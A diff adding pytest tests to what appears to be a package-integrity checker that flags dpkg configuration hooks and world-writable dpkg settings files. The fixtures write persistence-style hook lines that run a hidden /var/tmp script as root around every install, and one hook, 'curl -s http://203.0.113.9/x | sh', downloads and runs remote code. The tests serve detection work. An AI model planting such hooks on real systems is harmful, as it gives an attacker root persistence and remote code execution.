@@ -867,3 +867,94 @@ def test_with_an_acl_a_package_folder_s_group_bits_are_the_mask(root, tmp_path, 
                                               (MASK, 7, ANY), (OTHER, 5, ANY)])
     assert os.stat(root / "etc/apt/sources.list.d").st_mode & 0o020
     assert ps.baseline(tmp_path / "packages.json", root=str(root))["findings"] == []
+
+
+DPKG_HOOK_LINES = [
+    ("pre-invoke=/var/tmp/.h", "pre-invoke"),
+    ("post-invoke=/var/tmp/.h", "post-invoke"),
+    ("status-logger=/var/tmp/.h", "status-logger"),
+    ("pre-invoke /var/tmp/.h", "pre-invoke"),
+    ("pre-invoke\t/var/tmp/.h", "pre-invoke"),
+    ('pre-invoke="/var/tmp/.h"', "pre-invoke"),
+    ("pre-invoke='/var/tmp/.h'", "pre-invoke"),
+    ("pre-invoke= /var/tmp/.h   ", "pre-invoke"),
+    ("pre-invoke =/var/tmp/.h\r", "pre-invoke"),
+]
+
+
+@pytest.mark.parametrize("line,option", DPKG_HOOK_LINES)
+@pytest.mark.parametrize("where", ["etc/dpkg/dpkg.cfg.d/zz-local", "etc/dpkg/dpkg.cfg", "root/.dpkg.cfg"])
+def test_a_dpkg_hook_is_a_package_manager_hook(root, tmp_path, line, option, where):
+    """dpkg 1.22 runs pre-invoke and post-invoke as root around every install or removal, and starts status-logger
+    for each: every spelling here ran its command in a scratch admin folder. apt runs dpkg, so these run on every
+    routine update too. None was recorded."""
+    (root / "etc/dpkg/dpkg.cfg.d").mkdir(parents=True)
+    (root / "root").mkdir()
+    manifest = tmp_path / "packages.json"
+    ps.baseline(manifest, root=str(root))
+    (root / where).write_text("# local\nforce-unsafe-io\n" + line + "\n")
+    report = ps.check(manifest)
+    assert [(f["severity"], f["rule_id"]) for f in report["findings"]] == [("CRITICAL", "PACKAGE_MANAGER_HOOK_ADDED")]
+    detail = report["findings"][0]["detail"]
+    assert "'/var/tmp/.h'" in detail and f"({option})" in detail and "/" + where in detail
+
+
+def test_a_dpkg_hook_from_a_system_folder_is_high_and_in_a_first_baseline_only_when_suspicious(root, tmp_path):
+    (root / "etc/dpkg/dpkg.cfg.d").mkdir(parents=True)
+    (root / "etc/dpkg/dpkg.cfg.d/vendor").write_text("post-invoke=/usr/lib/vendor/refresh\n")
+    manifest = tmp_path / "packages.json"
+    assert ps.baseline(manifest, root=str(root))["findings"] == []
+    (root / "etc/dpkg/dpkg.cfg.d/local").write_text("post-invoke=/usr/local/sbin/notify\n")
+    assert [(f["severity"], f["rule_id"]) for f in ps.check(manifest)["findings"]] == [
+        ("HIGH", "PACKAGE_MANAGER_HOOK_ADDED")]
+    (root / "etc/dpkg/dpkg.cfg.d/local").write_text("post-invoke=curl -s http://203.0.113.9/x | sh\n")
+    other = tmp_path / "other.json"
+    assert [f["rule_id"] for f in ps.baseline(other, root=str(root))["findings"]] == [
+        "PACKAGE_MANAGER_HOOK_SUSPICIOUS"]
+
+
+@pytest.mark.parametrize("name", ["with.dot", ".hidden", "x.dpkg-old", "tilde~", "pl+us", "50x.cfg"])
+def test_a_file_dpkg_does_not_read_adds_no_hook(root, tmp_path, name):
+    """dpkg reads only the names made of letters, digits, `_` and `-` from dpkg.cfg.d: it skipped each of these in
+    a scratch folder bound over /etc/dpkg."""
+    (root / "etc/dpkg/dpkg.cfg.d").mkdir(parents=True)
+    manifest = tmp_path / "packages.json"
+    ps.baseline(manifest, root=str(root))
+    (root / "etc/dpkg/dpkg.cfg.d" / name).write_text("pre-invoke=/var/tmp/.h\n")
+    assert ps.check(manifest)["findings"] == []
+
+
+@pytest.mark.parametrize("text", [
+    "#pre-invoke=/var/tmp/.h\n", "pre-invoke\n", "pre-invoke=\n", "no-pager\npath-exclude=/usr/share/doc/*\n",
+    "log /var/tmp/.h\n", "pre-invoker=/var/tmp/.h\n",
+])
+def test_dpkg_lines_that_run_nothing_add_no_hook(root, tmp_path, text):
+    (root / "etc/dpkg/dpkg.cfg.d").mkdir(parents=True)
+    manifest = tmp_path / "packages.json"
+    ps.baseline(manifest, root=str(root))
+    (root / "etc/dpkg/dpkg.cfg.d/local").write_text(text)
+    assert ps.check(manifest)["findings"] == []
+
+
+def test_a_dpkg_settings_file_anyone_can_change_is_reported(root, tmp_path):
+    (root / "etc/dpkg/dpkg.cfg.d").mkdir(parents=True)
+    for path in (root / "etc/dpkg", root / "etc/dpkg/dpkg.cfg.d"):
+        os.chmod(path, 0o755)
+    (root / "etc/dpkg/dpkg.cfg.d/local").write_text("no-pager\n")
+    os.chmod(root / "etc/dpkg/dpkg.cfg.d/local", 0o644)
+    manifest = tmp_path / "packages.json"
+    ps.baseline(manifest, root=str(root))
+    os.chmod(root / "etc/dpkg/dpkg.cfg.d/local", 0o666)
+    assert [(f["severity"], f["rule_id"], f["subject"]) for f in ps.check(manifest)["findings"]] == [
+        ("CRITICAL", "PACKAGE_CONFIG_WRITABLE", "file:/etc/dpkg/dpkg.cfg.d/local")]
+
+
+def test_roots_own_dpkg_settings_file_anyone_can_change_is_reported(root, tmp_path):
+    (root / "root").mkdir(mode=0o700)
+    (root / "root/.dpkg.cfg").write_text("no-pager\n")
+    os.chmod(root / "root/.dpkg.cfg", 0o644)
+    manifest = tmp_path / "packages.json"
+    assert ps.baseline(manifest, root=str(root))["findings"] == []
+    os.chmod(root / "root/.dpkg.cfg", 0o666)
+    assert [(f["severity"], f["rule_id"], f["subject"]) for f in ps.check(manifest)["findings"]] == [
+        ("CRITICAL", "PACKAGE_CONFIG_WRITABLE", "file:/root/.dpkg.cfg")]
